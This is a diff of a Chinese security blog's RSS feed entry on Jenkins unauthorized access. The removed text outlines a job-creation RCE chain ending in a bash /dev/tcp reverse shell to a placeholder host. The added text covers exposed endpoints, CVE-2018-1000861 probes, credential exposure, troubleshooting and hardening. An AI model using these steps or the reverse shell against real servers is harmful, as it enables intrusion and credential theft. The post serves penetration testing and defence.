@@ -1,25 +1,65 @@
-<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>Jenkins on SoulJian小站</title><link>https://www.souljian.cn/tags/jenkins/</link><description>Recent content in Jenkins on SoulJian小站</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sun, 30 Aug 2026 10:00:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/jenkins/index.xml" rel="self" type="application/rss+xml"/><item><title>Jenkins未授权访问与代码执行利用</title><link>https://www.souljian.cn/p/751088127/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088127/</guid><description>&lt;blockquote&gt;
-&lt;p&gt;本文已合并原《Jenkins未授权与代码执行利用》的内容。&lt;/p&gt;
-&lt;/blockquote&gt;
-&lt;h2 id="一jenkins-利用链"&gt;一、Jenkins 利用链
-&lt;/h2&gt;&lt;img src="https://www.souljian.cn/img/jenkins-rce-chain.svg" alt="Jenkins 未授权到代码执行" /&gt;
-&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;① 发现 Jenkins → ② 确认未授权 → ③ 创建 Job → ④ 执行脚本 → ⑤ 反弹 Shell&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="二利用步骤"&gt;二、利用步骤
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 1&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 确认未授权&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 2&lt;/span&gt;&lt;span class="cl"&gt;curl -s http://target:8080/api/json
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 3&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 4&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 创建 Job（POST /createItem?name=exploit）&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 5&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# Content-Type: text/xml&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 6&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# body: &amp;lt;com.cloudbees....&amp;gt;&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 7&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 8&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 触发执行&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt; 9&lt;/span&gt;&lt;span class="cl"&gt;POST http://target:8080/job/exploit/build
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;10&lt;/span&gt;&lt;span class="cl"&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;11&lt;/span&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 反弹 Shell&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="ln"&gt;12&lt;/span&gt;&lt;span class="cl"&gt;bash -i &amp;gt;&lt;span class="p"&gt;&amp;amp;&lt;/span&gt; /dev/tcp/xxx/4444 0&amp;gt;&lt;span class="p"&gt;&amp;amp;&lt;/span&gt;&lt;span class="m"&gt;1&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="三防御加固"&gt;三、防御加固
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;启用 Jenkins 认证 · 网络隔离（不暴露公网）
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;启用 CSRF Protection · 限制 /api/* 访问
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;升级最新版本 · 审计 API 调用日志&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;h2 id="四小结"&gt;四、小结
-&lt;/h2&gt;&lt;p&gt;Jenkins 未授权 = 服务器 RCE。防御核心是&lt;strong&gt;认证 + 网络隔离 + CSRF 防护&lt;/strong&gt;。&lt;/p&gt;</description></item></channel></rss>
+<?xml version="1.0" encoding="utf-8" standalone="yes"?><rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>Jenkins on SoulJian小站</title><link>https://www.souljian.cn/tags/jenkins/</link><description>Recent content in Jenkins on SoulJian小站</description><generator>Hugo -- gohugo.io</generator><language>zh-cn</language><lastBuildDate>Sat, 28 Nov 2026 23:10:00 +0800</lastBuildDate><atom:link href="https://www.souljian.cn/tags/jenkins/index.xml" rel="self" type="application/rss+xml"/><item><title>Jenkins 未授权：三个入口与版本判法</title><link>https://www.souljian.cn/p/751088127/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088127/</guid><description>&lt;h2 id="第一屏先看版本头"&gt;第一屏：先看版本头
+&lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -sI https://target/ &lt;span class="p"&gt;|&lt;/span&gt; grep -i x-jenkins&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;返回 &lt;code&gt;X-Jenkins: 2.xxx&lt;/code&gt; 就把版本拿到了。这一步比任何扫描都准。&lt;/p&gt;
+&lt;table&gt;
+&lt;thead&gt;
+&lt;tr&gt;
+&lt;th&gt;入口&lt;/th&gt;
+&lt;th&gt;条件&lt;/th&gt;
+&lt;th&gt;能干什么&lt;/th&gt;
+&lt;/tr&gt;
+&lt;/thead&gt;
+&lt;tbody&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;/script&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;已登录管理员&lt;/td&gt;
+&lt;td&gt;Groovy 控制台，直接执行系统命令&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;/securityRealm/user/admin/descriptorByName/...&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;未登录，版本 ≤2.137 / LTS ≤2.121.2（CVE-2018-1000861）&lt;/td&gt;
+&lt;td&gt;动态路由调 Groovy，等价 RCE&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;/api/json&lt;/code&gt;、&lt;code&gt;/job/&amp;lt;name&amp;gt;/api/json&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;开了匿名读&lt;/td&gt;
+&lt;td&gt;泄露任务名、构建参数、仓库地址、凭据 ID&lt;/td&gt;
+&lt;/tr&gt;
+&lt;tr&gt;
+&lt;td&gt;&lt;code&gt;/credentials/&lt;/code&gt;&lt;/td&gt;
+&lt;td&gt;匿名或有弱口令&lt;/td&gt;
+&lt;td&gt;凭据列表（值加密，但 ID 全暴露）&lt;/td&gt;
+&lt;/tr&gt;
+&lt;/tbody&gt;
+&lt;/table&gt;
+&lt;h2 id="最小验证无害"&gt;最小验证（无害）
+&lt;/h2&gt;&lt;p&gt;先确认匿名能读：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s https://target/api/json &lt;span class="p"&gt;|&lt;/span&gt; head -40&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;能看到任务列表就是匿名可读。再判是不是老版本：&lt;/p&gt;
+&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s -o /dev/null -w &lt;span class="s2"&gt;&amp;#34;%{http_code}&amp;#34;&lt;/span&gt; &lt;span class="se"&gt;\
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="s2"&gt;&amp;#34;https://target/securityRealm/user/admin/descriptorByName/jenkins.security.ApiTokenProperty/generateNewToken&amp;#34;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
+&lt;p&gt;回 200/302 而不是 404，说明动态路由可达，老版本 RCE 有机会。&lt;/p&gt;
+&lt;h2 id="为什么-ci-服务器特别危险"&gt;为什么 CI 服务器特别危险
+&lt;/h2&gt;&lt;p&gt;Jenkins 天然持有：代码仓库凭据、镜像仓库口令、部署用的 SSH key、云厂商 AK。&lt;strong&gt;它被拿下，等于整条交付链被拿下&lt;/strong&gt;，比拿一台普通 Web 服务器严重得多。&lt;/p&gt;
+&lt;p&gt;所以实战里 Jenkins 的优先级高于一般资产，判到未授权就先看凭据，而不是先想 RCE。&lt;/p&gt;
+&lt;h2 id="打不通怎么查"&gt;打不通怎么查
+&lt;/h2&gt;&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;&lt;code&gt;X-Jenkins&lt;/code&gt; 头被去掉&lt;/strong&gt;：反向代理抹了头，看 &lt;code&gt;/api/json&lt;/code&gt; 里的版本字段或报错页。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;/script 回 403&lt;/strong&gt;：需要登录，走老版本动态路由那条。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;动态路由也 404&lt;/strong&gt;：版本已经修了（2.138+），这条路结束。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;有登录页但匿名可读&lt;/strong&gt;：只泄露信息，不含 RCE，报告按中危写，别夸大。&lt;/li&gt;
+&lt;/ul&gt;
+&lt;h2 id="加固"&gt;加固
+&lt;/h2&gt;&lt;ol&gt;
+&lt;li&gt;关闭匿名读：&lt;code&gt;Configure Global Security&lt;/code&gt; 里去掉 &lt;code&gt;Anyone can do anything&lt;/code&gt;&lt;/li&gt;
+&lt;li&gt;升级到 2.138.1 / LTS 2.121.3 以上，彻底修掉 CVE-2018-1000861&lt;/li&gt;
+&lt;li&gt;Jenkins &lt;strong&gt;绝不暴露公网&lt;/strong&gt;，只在内网或 VPN 后&lt;/li&gt;
+&lt;li&gt;凭据用 Jenkins Credentials 存，别写在 Job 脚本里&lt;/li&gt;
+&lt;li&gt;开审计插件，记录谁在 &lt;code&gt;/script&lt;/code&gt; 里跑过什么&lt;/li&gt;
+&lt;/ol&gt;
+&lt;h2 id="常见误解"&gt;常见误解
+&lt;/h2&gt;&lt;ul&gt;
+&lt;li&gt;&lt;strong&gt;「Jenkins 只是个构建工具」&lt;/strong&gt;：它是凭据中心 + 部署入口，价值等于运维堡垒机。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;「有登录页就没问题」&lt;/strong&gt;：匿名可读 + 老版本动态路由，两样都不需要账号。&lt;/li&gt;
+&lt;li&gt;&lt;strong&gt;「升级 Jenkins 很麻烦」&lt;/strong&gt;：比被拿一次便宜得多。&lt;/li&gt;
+&lt;/ul&gt;</description></item></channel></rss>
